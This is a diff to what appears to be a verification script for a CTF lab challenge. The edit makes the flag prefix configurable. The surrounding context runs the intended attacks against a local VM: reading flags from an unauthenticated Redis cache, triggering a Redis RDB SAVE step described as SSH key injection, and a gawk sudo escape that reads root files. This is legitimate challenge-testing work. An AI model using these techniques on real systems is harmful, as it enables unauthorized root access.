@@ -25,6 +25,7 @@ PORT=2220
 HOST="ctfbuilder@127.0.0.1"
 SSH_OPTS=(-i "$KEY" -p "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10)
 RELEASE_SECRET=$(cat ../organizer/release-secret.txt)
+FLAG_PREFIX="${FLAG_PREFIX:-HLC}"
 
 SSH() { ssh "${SSH_OPTS[@]}" "$HOST" "$@"; }
 SCP() { scp -i "$KEY" -P "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null "$@"; }
@@ -35,7 +36,7 @@ check() {
     want=$(python3 -c "
 import hmac, hashlib
 d = hmac.new('$RELEASE_SECRET'.encode(), f'fathomline-expert-telemetrycache:$n'.encode(), hashlib.sha256).hexdigest()
-print(f'HLC{{{d[:10]}}}')")
+print(f'$FLAG_PREFIX{{{d[:10]}}}')")
     if [ "$got" = "$want" ]; then
         echo "flag $n: OK ($got)"
     else
@@ -48,11 +49,11 @@ echo "== Attacker-side prerequisites (ctfbuilder standing in for the player's ow
 SSH "command -v redis-cli >/dev/null 2>&1" || { echo "redis-cli missing on guest -- provisioning didn't install redis-server?" >&2; exit 1; }
 
 echo "== Flags 1-3: cached telemetry/ops data in the exposed, unauthenticated cache =="
-F1=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET cache:banner" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F1=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET cache:banner" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 1 "$F1"
-F2=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET ops:writepaths" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F2=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET ops:writepaths" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 2 "$F2"
-F3=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET ops:debug" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F3=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET ops:debug" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 3 "$F3"
 
 echo "== Flags 4-6: the real unauthenticated-Redis RCE (SSH key injection via RDB SAVE) =="
@@ -74,7 +75,7 @@ SSH "redis-cli -h 127.0.0.1 -p 6379 save"
 
 F4=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:hijack" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:hijack" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F4="$OUT"; break; fi
     sleep 2
 done
@@ -82,7 +83,7 @@ check 4 "$F4"
 
 F5=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:keywrite" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:keywrite" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F5="$OUT"; break; fi
     sleep 2
 done
@@ -97,7 +98,7 @@ SSH_PID=$!
 
 F6=0
 for i in $(seq 1 10); do
-    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:firstlogin" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "redis-cli -h 127.0.0.1 -p 6379 GET telemetry:alerts:firstlogin" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F6="$OUT"; break; fi
     sleep 1
 done
@@ -111,17 +112,17 @@ if [ -z "$SESSION_OUT" ]; then
     cat /tmp/ttc-verify-session.err >&2 || true
     exit 1
 fi
-F7=$(echo "$SESSION_OUT" | sed -n '/FLAG7START/,/FLAG8START/p' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F7=$(echo "$SESSION_OUT" | sed -n '/FLAG7START/,/FLAG8START/p' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 7 "$F7"
-F8=$(echo "$SESSION_OUT" | sed -n '/FLAG8START/,$p' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F8=$(echo "$SESSION_OUT" | sed -n '/FLAG8START/,$p' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 8 "$F8"
 
 echo "== Flags 9-10: real 'gawk' GTFOBins privesc (passwordless sudo) =="
 ROOT_OUT=$(timeout 20 ssh -i /tmp/ttc-verify-id -p "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null \
     tcache@127.0.0.1 "sudo gawk 'BEGIN {system(\"cat /var/log/telemetrycache_ops.log; cat /root/root.txt\")}'")
-F9=$(echo "$ROOT_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n '1p')
+F9=$(echo "$ROOT_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n '1p')
 check 9 "$F9"
-F10=$(echo "$ROOT_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n '2p')
+F10=$(echo "$ROOT_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n '2p')
 check 10 "$F10"
 
 echo "== Confirming tcache genuinely has no broader sudo rights =="
